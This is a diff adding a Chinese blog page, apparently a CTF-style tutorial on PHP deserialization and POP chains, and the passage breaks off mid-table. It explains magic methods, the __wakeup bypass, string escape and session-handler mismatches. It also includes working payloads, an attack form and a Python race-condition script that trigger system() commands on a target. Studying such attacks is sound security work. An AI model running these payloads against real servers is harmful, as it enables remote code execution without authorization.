@@ -1,0 +1,1031 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>PHP 反序列化与 POP 链 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>PHP 反序列化与 POP 链</span></div>
+    <h1 class="board-h1">PHP 反序列化与 POP 链</h1>
+    <div class="board-meta">PHP Deserialization / POP Chain &nbsp;·&nbsp; 1 篇资料 &nbsp;·&nbsp; 10 个主题</div>
+    <p class="board-intro">序列化格式与可见属性差异，魔术方法执行顺序，__wakeup 绕过、字符逃逸、Session 与 Phar 反序列化，最后落到 POP 链与 Typecho 实例分析。</p>
+    <div class="board-topics">
+        <span class="board-chip">序列化格式</span>
+        <span class="board-chip">protected / private null 字节</span>
+        <span class="board-chip">魔术方法完整顺序</span>
+        <span class="board-chip">__wakeup 绕过 CVE-2016-7124</span>
+        <span class="board-chip">序列化字符逃逸</span>
+        <span class="board-chip">Session 反序列化</span>
+        <span class="board-chip">Phar 反序列化</span>
+        <span class="board-chip">POP 链构造</span>
+        <span class="board-chip">Typecho POP 链</span>
+        <span class="board-chip">命令执行过滤绕过</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">PHP 反序列化漏洞完整总结</a> <span class="board-count">序列化基础、魔术方法详解、核心绕过技巧、POP 链</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">PHP 反序列化漏洞完整总结</h2>
+            <p class="board-src-note">序列化基础、魔术方法详解、核心绕过技巧、POP 链</p>
+            <div class="content md-body">
+<h1>PHP 反序列化漏洞</h1>
+<hr />
+<h2>一、序列化基础</h2>
+<h3>1.1 序列化与反序列化</h3>
+<p>PHP 序列化 (<code>serialize()</code>) 将对象/变量转换为字符串以便存储和传输，反序列化 (<code>unserialize()</code>) 将字符串还原。</p>
+<p>序列化字符串格式：</p>
+<table>
+<thead>
+<tr>
+<th>字符</th>
+<th>类型</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>s</code></td>
+<td>string</td>
+<td><code>s:6:"benben";</code></td>
+</tr>
+<tr>
+<td><code>i</code></td>
+<td>integer</td>
+<td><code>i:123;</code></td>
+</tr>
+<tr>
+<td><code>b</code></td>
+<td>boolean</td>
+<td><code>b:1;</code></td>
+</tr>
+<tr>
+<td><code>d</code></td>
+<td>double</td>
+<td><code>d:3.14;</code></td>
+</tr>
+<tr>
+<td><code>a</code></td>
+<td>array</td>
+<td><code>a:2:{i:0;s:1:"a";i:1;s:1:"b";}</code></td>
+</tr>
+<tr>
+<td><code>O</code></td>
+<td>object</td>
+<td><code>O:4:"User":1:{s:8:"username";s:6:"benben";}</code></td>
+</tr>
+<tr>
+<td><code>N</code></td>
+<td>NULL</td>
+<td><code>N;</code></td>
+</tr>
+</tbody>
+</table>
+<h3>1.2 不同可见属性的序列化差异</h3>
+<p>属性的可见性直接影响序列化结果：</p>
+<pre><code class="language-php">&lt;?php
+class User {
+    public $pub = &quot;public&quot;;
+    protected $pro = &quot;protected&quot;;      // 属性名前加 \0*\0
+    private $pri = &quot;private&quot;;
+}
+</code></pre>
+<ul>
+<li><strong>public</strong>: 属性名正常显示 — <code>s:3:"pub"</code></li>
+<li><strong>protected</strong>: 属性名前加 <code>%00*%00</code> (即 <code>\0*\0</code>)，序列化后长度需 +3</li>
+<li>如 <code>s:6:"\0*\0pro"</code> — 明明 3 个字符却写 s:6</li>
+<li><strong>private</strong>: 属性名前加 <code>%00类名%00</code>, 长度需 + 类名长度 + 2</li>
+<li>如 <code>s:12:"\0User\0pri"</code> — 5 个字符写 s:12</li>
+</ul>
+<p>Payload 构造时需用 URL 编码 <code>%00</code> 或 chr(0) 代替 null 字节。</p>
+<hr />
+<h2>二、魔术方法 (Magic Methods)</h2>
+<h3>2.1 完整的魔术方法列表</h3>
+<table>
+<thead>
+<tr>
+<th>方法</th>
+<th>触发时机</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>__construct()</code></td>
+<td>对象 new 实例化时触发 (反序列化<strong>不会</strong>触发)</td>
+</tr>
+<tr>
+<td><code>__destruct()</code></td>
+<td>对象被销毁/脚本结束时触发</td>
+</tr>
+<tr>
+<td><code>__sleep()</code></td>
+<td><code>serialize()</code> 序列化<strong>之前</strong>触发，需返回要序列化的属性数组</td>
+</tr>
+<tr>
+<td><code>__wakeup()</code></td>
+<td><code>unserialize()</code> 反序列化<strong>之后</strong>立即触发</td>
+</tr>
+<tr>
+<td><code>__toString()</code></td>
+<td>对象被当作<strong>字符串</strong>使用时触发 (如 <code>echo $obj</code>, <code>.</code> 拼接)</td>
+</tr>
+<tr>
+<td><code>__call($name, $args)</code></td>
+<td>调用对象中<strong>不可访问</strong>的方法时触发</td>
+</tr>
+<tr>
+<td><code>__callStatic($name, $args)</code></td>
+<td>静态上下文调用不可访问方法时触发</td>
+</tr>
+<tr>
+<td><code>__get($name)</code></td>
+<td>读取<strong>不可访问或不存在</strong>的属性时触发</td>
+</tr>
+<tr>
+<td><code>__set($name, $value)</code></td>
+<td>给<strong>不可访问或不存在</strong>属性赋值时触发</td>
+</tr>
+<tr>
+<td><code>__isset($name)</code></td>
+<td>对不可访问属性调用 <code>isset()</code> 或 <code>empty()</code> 时触发</td>
+</tr>
+<tr>
+<td><code>__unset($name)</code></td>
+<td>对不可访问属性调用 <code>unset()</code> 时触发</td>
+</tr>
+<tr>
+<td><code>__invoke($args)</code></td>
+<td>把对象当<strong>函数</strong>调用时触发</td>
+</tr>
+<tr>
+<td><code>__clone()</code></td>
+<td><code>clone</code> 对象时触发</td>
+</tr>
+<tr>
+<td><code>__debugInfo()</code></td>
+<td><code>var_dump()</code> 对象时触发</td>
+</tr>
+<tr>
+<td><code>__set_state($array)</code></td>
+<td><code>var_export()</code> 时触发</td>
+</tr>
+<tr>
+<td><code>__serialize()</code></td>
+<td>PHP 7.4+ 序列化时优先于 <code>__sleep()</code></td>
+</tr>
+<tr>
+<td><code>__unserialize()</code></td>
+<td>PHP 7.4+ 反序列化时优先于 <code>__wakeup()</code></td>
+</tr>
+</tbody>
+</table>
+<h3>2.2 完整执行顺序</h3>
+<pre><code>new 实例化: __construct()
+     ↓
+serialize(): __sleep() → 序列化
+     ↓
+unserialize(): 反序列化 → __wakeup()
+     ↓
+脚本结束: __destruct()
+</code></pre>
+<p>注意：<strong>反序列化不会调用 <code>__construct()</code></strong>，这个特性常用于 POP 链构造。</p>
+<hr />
+<h2>三、魔术方法详解</h2>
+<h3>3.1 <code>__construct()</code> — 构造函数</h3>
+<p>在实例化对象时自动执行。<strong>反序列化不会触发。</strong></p>
+<pre><code class="language-php">&lt;?php
+class User {
+    public $username;
+    public function __construct($username) {
+        $this-&gt;username = $username;
+        echo &quot;触发了构造函数1次&quot;;
+    }
+}
+$test = new User(&quot;benben&quot;);   // 触发
+$text = new User(&quot;src&quot;);      // 触发
+$ser = serialize($test);
+unserialize($ser);            // 不触发 __construct
+?&gt;
+</code></pre>
+<h3>3.2 <code>__destruct()</code> — 析构函数</h3>
+<p>对象的所有引用被删除或脚本结束时执行。</p>
+<pre><code class="language-php">&lt;?php
+class User {
+    public function __destruct() {
+        echo &quot;触发了析构函数1次&lt;br /&gt;&quot;;
+    }
+}
+$test = new User(&quot;benben&quot;);   // 赋值给 $test
+$ser = serialize($test);      // 序列化
+unserialize($ser);            // 临时对象，马上销毁 → 触发一次
+?&gt;
+// 脚本结束，$test 销毁 → 再触发一次析构
+</code></pre>
+<h3>3.3 <code>__sleep()</code> — 序列化前调用</h3>
+<p><code>serialize()</code> 调用前先检查是否存在 <code>__sleep()</code>，若存在则先调用，返回需要序列化的属性数组。</p>
+<pre><code class="language-php">&lt;?php
+class User {
+    public $name;
+    public $password;
+    public function __sleep() {
+        // 只序列化 name，不序列化 password
+        return array(&quot;name&quot;);
+    }
+}
+?&gt;
+</code></pre>
+<p>功能：
+- 清理对象，删除不必要的属性
+- 若方法不返回任何内容，序列化结果为 <code>N;</code> 并产生 <code>E_NOTICE</code></p>
+<h3>3.4 <code>__wakeup()</code> — 反序列化后调用</h3>
+<p><code>unserialize()</code> 时自动调用，用于重建对象状态（如重连数据库）。</p>
+<h3>3.5 <code>__toString()</code> — 对象转字符串时调用</h3>
+<p><strong>触发场景</strong>（POP 链中极为常用）：
+- <code>echo $obj;</code>
+- <code>print $obj;</code>
+- 字符串拼接：<code>"hello" . $obj</code>
+- 在字符串函数中使用对象，如 <code>strlen($obj)</code>, <code>substr($obj, 0, 3)</code>
+- <code>sprintf()</code>、<code>preg_match()</code> 等期望字符串参数的函数</p>
+<pre><code class="language-php">&lt;?php
+class User {
+    public function __toString() {
+        return &quot;User Object&quot;;
+    }
+}
+$obj = new User();
+echo $obj;        // 触发 __toString()
+$str = &quot;A&quot; . $obj; // 触发 __toString()
+?&gt;
+</code></pre>
+<h3>3.6 <code>__get($name)</code> — 访问不可访问属性</h3>
+<p>读取不可访问（protected/private）<strong>或不存在</strong>的属性时触发。<code>$name</code> 为属性名。</p>
+<pre><code class="language-php">&lt;?php
+class User {
+    protected $password = &quot;secret&quot;;
+    public function __get($name) {
+        echo &quot;尝试访问不可访问属性: &quot; . $name;
+    }
+}
+$obj = new User();
+echo $obj-&gt;password;   // 触发 __get('password')
+echo $obj-&gt;unknown;    // 触发 __get('unknown')
+?&gt;
+</code></pre>
+<h3>3.7 <code>__set($name, $value)</code> — 给不可访问属性赋值</h3>
+<pre><code class="language-php">&lt;?php
+class User {
+    protected $data;
+    public function __set($name, $value) {
+        echo &quot;尝试给 $name 赋值 $value&quot;;
+    }
+}
+$obj = new User();
+$obj-&gt;password = &quot;123456&quot;;   // 触发 __set
+?&gt;
+</code></pre>
+<h3>3.8 <code>__call($name, $args)</code> — 调用不存在的方法</h3>
+<pre><code class="language-php">&lt;?php
+class User {
+    public function __call($name, $args) {
+        echo &quot;调用了不存在的方法: $name&quot;;
+        var_dump($args);
+    }
+}
+$obj = new User();
+$obj-&gt;run(&quot;arg1&quot;, &quot;arg2&quot;);   // 触发 __call
+?&gt;
+</code></pre>
+<h3>3.9 <code>__invoke()</code> — 对象当函数调用</h3>
+<pre><code class="language-php">&lt;?php
+class CallableClass {
+    public function __invoke($param) {
+        echo &quot;对象被当函数调用，参数: $param&quot;;
+    }
+}
+$obj = new CallableClass();
+$obj(&quot;hello&quot;);   // 触发 __invoke
+?&gt;
+</code></pre>
+<hr />
+<h2>四、核心绕过技巧</h2>
+<h3>4.1 <code>__wakeup()</code> 绕过 (CVE-2016-7124)</h3>
+<p><strong>原理</strong>：当序列化字符串中对象属性个数的数字<strong>大于</strong>实际属性数量时，<code>__wakeup()</code> 被跳过。</p>
+<p><strong>适用版本</strong>：
+- PHP &lt; 5.6.25
+- PHP 7.x &lt; 7.0.10</p>
+<pre><code class="language-php">// 正常序列化, O:4:&quot;User&quot;:1:{...}
+// 修改为, O:4:&quot;User&quot;:2:{...} → __wakeup() 被绕过！
+</code></pre>
+<p><strong>Payload 构造示例</strong>：</p>
+<pre><code>正常: O:4:&quot;User&quot;:1:{s:3:&quot;cmd&quot;;s:6:&quot;whoami&quot;;}
+绕过: O:4:&quot;User&quot;:2:{s:3:&quot;cmd&quot;;s:6:&quot;whoami&quot;;}   // 把 1 改成 2
+</code></pre>
+<h3>4.2 protected/private 属性的 null 字节处理</h3>
+<p>由于 protected 属性含 <code>\0*\0</code>，private 含 <code>\0类名\0</code>，直接输出/复制会截断，构造 Payload 时需用以下方式：</p>
+<pre><code class="language-python"># Python 构造
+payload = 'O:4:&quot;User&quot;:1:{s:9:&quot;\0*\0cmd&quot;;s:6:&quot;whoami&quot;;}'
+# URL 编码
+payload_encoded = payload.replace('\0', '%00')
+</code></pre>
+<pre><code class="language-php">// PHP 构造
+class User { protected $cmd = &quot;whoami&quot;; }
+echo urlencode(serialize([new User]));
+</code></pre>
+<h3>4.3 PHP 序列化字符逃逸</h3>
+<p><strong>场景</strong>：序列化字符串在存入/取出过程中，某些字符被<strong>替换</strong>（过滤、转义），从而造成字符串长度与实际内容不匹配。</p>
+<h4>类型一：变长过滤（字符增多）</h4>
+<p>过滤后字符数<strong>增加</strong>，利用多出的字符"吃掉"后面的内容。</p>
+<pre><code class="language-php">// 过滤规则: &quot;bad&quot; → &quot;good&quot;（3字符变4字符）
+// 构造 payload，利用多出的长度吞掉后续闭合符
+</code></pre>
+<p><strong>例子</strong>：假设过滤把 <code>f</code> 替换为 <code>ff</code></p>
+<pre><code>原始: s:6:&quot;aaaaaa&quot;;s:3:&quot;cmd&quot;;s:6:&quot;whoami&quot;;}
+过滤 f → ff 后，长度不变但内容变长 → 可吞掉 &quot;;s:3:&quot;cmd&quot;; 使其成为字符串的一部分
+构造: aaaaaaaaaa&quot;;s:3:&quot;cmd&quot;;s:6:&quot;whoami&quot;;}
+                  ↑ 前面10个 a，过滤后没变化，直接闭合
+</code></pre>
+<h4>类型二：缩短过滤（字符减少）</h4>
+<p>过滤后字符数<strong>减少</strong>，通过构造额外的序列化内容来补齐长度。</p>
+<pre><code class="language-php">// 过滤规则: &quot;script&quot; → &quot;&quot;（7字符变0字符）
+// 利用缩短的空间注入额外的序列化数据
+</code></pre>
+<h3>4.4 Session 反序列化</h3>
+<h4>4.4.1 漏洞原理</h4>
+<p>当不同的 Session 序列化处理器<strong>混用</strong>时，可构造恶意数据实现反序列化攻击。</p>
+<p>PHP 的 session 序列化处理器由 <code>session.serialize_handler</code> 配置决定：</p>
+<table>
+<thead>
+<tr>
+<th>处理器</th>
+<th>配置值</th>
+<th>存储格式</th>
+<th>分隔方式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>php</code></td>
+<td><code>ini_set('session.serialize_handler', 'php')</code></td>
+<td><code>键名\|序列化值</code></td>
+<td>以 <code>\|</code> 为分隔符，<code>\|</code> 之前为键名，之后为 <code>unserialize()</code> 处理的序列化值</td>
+</tr>
+<tr>
+<td><code>php_serialize</code></td>
+<td><code>ini_set('session.serialize_handler', 'php_serialize')</code></td>
+<td><code>a:1:{s:4:"key";s:6:"value";}</code></td>
+<td>整个 <code>$_SESSION</code> 数组一起 <code>serialize()</code>，与普通序列化格式相同</td>
+</tr>
+<tr>
+<td><code>php_binary</code></td>
+<td><code>ini_set('session.serialize_handler', 'php_binary')</code></td>
+<td><code>二进制长度前缀 + 键名 + 序列化值</code></td>
+<td>键名长度以 ASCII 字符表示，后跟键名和序列化值</td>
+</tr>
+</tbody>
+</table>
+<p><strong>三种处理器的存储示例</strong>（假设 <code>$_SESSION['user'] = "admin"</code>）：</p>
+<pre><code class="language-php">// php 处理器存储（文件内容）：
+// user|s:5:&quot;admin&quot;;
+
+// php_serialize 处理器存储：
+// a:1:{s:4:&quot;user&quot;;s:5:&quot;admin&quot;;}
+
+// php_binary 处理器存储：
+// 二进制长度前缀: user + s:5:&quot;admin&quot;;
+</code></pre>
+<h4>4.4.2 攻击条件与利用流程</h4>
+<p><strong>核心条件</strong>：session 的<strong>写入</strong>和<strong>读取</strong>使用不同的序列化处理器。</p>
+<p>最常见的攻击场景：
+- 写入用 <code>php_serialize</code>（正常 <code>serialize()</code> 格式）
+- 读取用 <code>php</code>（以 <code>|</code> 为分隔符）</p>
+<p><strong>攻击流程</strong>：</p>
+<pre><code>攻击者通过某种方式（如注册/留言功能）写入一个值为
+   &quot;|恶意序列化payload&quot;     ← 注意前面有一个 |
+到 $_SESSION 中
+
+↓ php_serialize 序列化后存入文件：
+
+  a:1:{s:8:&quot;username&quot;;s:30:&quot;|恶意序列化payload&quot;;}
+                               ↑ 这个 | 在 php_serialize 看来就是普通字符
+
+↓ 但读取时用的是 php 处理器：
+
+  php 处理器解析逻辑：
+    读到 | 之前的部分 → &quot;用户名部分&quot;（当成键名忽略）
+    读到 | 之后的部分 → &quot;恶意序列化payload&quot;（当成序列化值，交给 unserialize()）
+
+↓ 结果：恶意序列化数据被 unserialize() 解析 → 触发魔术方法 → RCE
+</code></pre>
+<p><strong>漏洞代码示例</strong>：</p>
+<pre><code class="language-php">&lt;?php
+// test.php — 注意：不同文件使用了不同的 session 处理器
+
+// index.php — 使用 php_serialize 处理器（写入端）
+ini_set('session.serialize_handler', 'php_serialize');
+session_start();
+$_SESSION['user'] = $_GET['user'];  // 用户可控输入被存入 session
+
+
+// verify.php — 使用 php 处理器（读取端）
+ini_set('session.serialize_handler', 'php');
+session_start();
+// session_start() 内部读取 session 文件
+// 用 php 格式解析 → 触发 unserialize()
+// → 攻击者提前在 user 中写入了 |恶意payload
+// → 恶意 payload 被反序列化执行
+</code></pre>
+<p><strong>手工验证</strong>：</p>
+<pre><code class="language-php">&lt;?php
+// 1. 在 php_serialize 模式下写入
+ini_set('session.serialize_handler', 'php_serialize');
+session_start();
+$_SESSION['test'] = '|O:8:&quot;TestClass&quot;:0:{}';  // 恶意 payload
+// session 文件内容：a:1:{s:4:&quot;test&quot;;s:21:&quot;|O:8:&quot;TestClass&quot;:0:{}&quot;;}
+
+// 2. 另一个页面以 php 模式读取
+ini_set('session.serialize_handler', 'php');
+session_start();
+// php 处理器读到 | 后，把 O:8:&quot;TestClass&quot;:0:{} 当作序列化数据 unserialize()
+// → TestClass 被实例化 → 如果 TestClass 有 __destruct() / __wakeup() → 触发漏洞
+</code></pre>
+<h4>4.4.3 session.upload_progress 利用（无需序列化入口点）</h4>
+<p><strong>背景</strong>：当题目没有显式 <code>unserialize()</code> 但存在可利用的类时，可以利用 <code>session.upload_progress</code> 往 <code>$_SESSION</code> 中写入任意数据。</p>
+<p><strong>相关 PHP 配置</strong>（<code>php.ini</code>）：</p>
+<pre><code class="language-ini">session.upload_progress.enabled = On        ; 默认开启
+session.upload_progress.cleanup = On        ; 默认开启，读取后清除 progress 数据
+session.upload_progress.prefix = &quot;upload_progress_&quot;
+session.upload_progress.name = &quot;PHP_SESSION_UPLOAD_PROGRESS&quot;
+session.upload_progress.freq = &quot;1%&quot;
+session.upload_progress.min_freq = &quot;1&quot;
+</code></pre>
+<p><strong>工作原理</strong>：</p>
+<pre><code>1. 上传文件时，表单中带上 PHP_SESSION_UPLOAD_PROGRESS 变量
+2. PHP 检测到上传 → 自动在 $_SESSION 中写入上传进度数据
+3. 写入的 key 名 = upload_progress_前缀 + 用户提交的 PHP_SESSION_UPLOAD_PROGRESS 值
+4. 写入的 value 中包含文件名（用户可控）
+5. 如果在 value 中加入 | 和序列化 payload → 配合 php 处理器 → 触发反序列化
+</code></pre>
+<p><strong>关键点</strong>：<code>session.upload_progress.cleanup = On</code> 意味着进度数据<strong>读取后立即被清除</strong>，因此需要<strong>条件竞争（Race Condition）</strong>——在上传的同时不断地用另一个线程向目标发送请求，在 session 数据被清除之前竞争成功。</p>
+<p><strong>攻击 HTML 表单</strong>：</p>
+<pre><code class="language-html">&lt;form action=&quot;http://target.com/index.php&quot; method=&quot;POST&quot; enctype=&quot;multipart/form-data&quot;&gt;
+    &lt;!-- PHP_SESSION_UPLOAD_PROGRESS 的 value 就是注入点 --&gt;
+    &lt;input type=&quot;hidden&quot; name=&quot;PHP_SESSION_UPLOAD_PROGRESS&quot; 
+           value=&quot;|O:8:TestClass:1:{s:3:cmd;s:6:whoami;}&quot; /&gt;
+    &lt;input type=&quot;file&quot; name=&quot;file&quot; /&gt;
+    &lt;input type=&quot;submit&quot; /&gt;
+&lt;/form&gt;
+</code></pre>
+<p><strong>Python 条件竞争脚本</strong>：</p>
+<pre><code class="language-python">import requests
+import threading
+import time
+
+TARGET = &quot;http://target.com/index.php&quot;
+PAYLOAD = '|O:8:&quot;TestClass&quot;:1:{s:3:&quot;cmd&quot;;s:6:&quot;whoami&quot;;}'
+
+def upload():
+    &quot;&quot;&quot;持续上传，不断写入 session 数据&quot;&quot;&quot;
+    while True:
+        try:
+            files = {'file': ('test.txt', b'a' * 1000, 'text/plain')}
+            data = {'PHP_SESSION_UPLOAD_PROGRESS': PAYLOAD}
+            requests.post(TARGET, files=files, data=data,
+                          cookies={'PHPSESSID': 'attacker_session_id'})
+        except:
+            pass
+
+def trigger():
+    &quot;&quot;&quot;持续访问，在 session 被清除前竞争触发反序列化&quot;&quot;&quot;
+    while True:
+        try:
+            r = requests.get(TARGET, 
+                           cookies={'PHPSESSID': 'attacker_session_id'})
+            if 'flag' in r.text or 'success' in r.text:
+                print(f&quot;[+] GOT FLAG: {r.text}&quot;)
+                break
+        except:
+            pass
+
+# 启动条件竞争
+for _ in range(10):
+    threading.Thread(target=upload, daemon=True).start()
+    threading.Thread(target=trigger, daemon=True).start()
+
+time.sleep(60)  # 跑 60 秒
+</code></pre>
+<h4>4.4.4 完整攻击链示例</h4>
+<p>假设目标有两个关键文件：</p>
+<p><strong>config.php</strong> — 定义了可利用的类：</p>
+<pre><code class="language-php">&lt;?php
+class Evil {
+    public $cmd;
+    public function __destruct() {
+        system($this-&gt;cmd);
+    }
+}
+</code></pre>
+<p><strong>index.php</strong> — 使用 php 处理器读取 session：</p>
+<pre><code class="language-php">&lt;?php
+ini_set('session.serialize_handler', 'php');  // 用 php 处理器读取
+session_start();
+// 业务逻辑...
+</code></pre>
+<p><strong>another.php</strong> — 使用 php_serialize 写入 session（用户可控）：</p>
+<pre><code class="language-php">&lt;?php
+ini_set('session.serialize_handler', 'php_serialize');  // 用 php_serialize 处理器写入
+session_start();
+$_SESSION['user'] = $_POST['username'];  // 用户输入可控
+</code></pre>
+<p><strong>攻击步骤</strong>：</p>
+<pre><code class="language-python"># 1. 生成 Evil 类 payload
+import requests
+# Evil 类, cmd = &quot;cat /flag&quot;
+payload = 'O:4:&quot;Evil&quot;:1:{s:3:&quot;cmd&quot;;s:9:&quot;cat /flag&quot;;}'
+
+# 2. 在 another.php 写入带 | 前缀的 payload
+session = requests.Session()
+session.post('http://target.com/another.php', data={
+    'username': f'|{payload}'  # | + 序列化数据
+})
+# session 文件内容：
+# a:1:{s:4:&quot;user&quot;;s:55:&quot;|O:4:&quot;Evil&quot;:1:{s:3:&quot;cmd&quot;;s:9:&quot;cat /flag&quot;;}&quot;;}
+
+# 3. 访问 index.php → php 处理器解析 session →
+#    | 后的 O:4:&quot;Evil&quot;:1:... 被 unserialize() →
+#    Evil::__destruct() → system(&quot;cat /flag&quot;) → 拿到 flag
+r = session.get('http://target.com/index.php', cookies=session.cookies)
+print(r.text)
+</code></pre>
+<h4>4.4.5 php_binary 处理器利用</h4>
+<p><code>php_binary</code> 处理器的格式为：<code>键名长度(ASCII字符) + 键名 + 序列化值</code></p>
+<pre><code class="language-php">// $_SESSION['test'] = &quot;hello&quot;;
+// php_binary 存储：
+// \x04test|s:5:&quot;hello&quot;;
+//  ↑  \x04 = ASCII 4 = 键名&quot;test&quot;的长度
+</code></pre>
+<p>利用思路与 <code>php</code> 处理器类似——在值中插入 <code>|</code>，后面的内容会被当作反序列化数据处理。但要注意二进制长度前缀会被计算在内。</p>
+<p><strong>混合利用示例</strong>：</p>
+<pre><code>场景：写入端 php_binary，读取端 php
+
+写入数据为： |序列化payload
+↓
+php_binary 存储格式：\x04test|s:5:&quot;|序列化payload&quot;;
+↓
+php 读取时：| 前面 → 键名（含二进制垃圾），| 后面 → 被 unserialize()
+</code></pre>
+<h4>4.4.6 利用条件总结</h4>
+<table>
+<thead>
+<tr>
+<th>条件</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
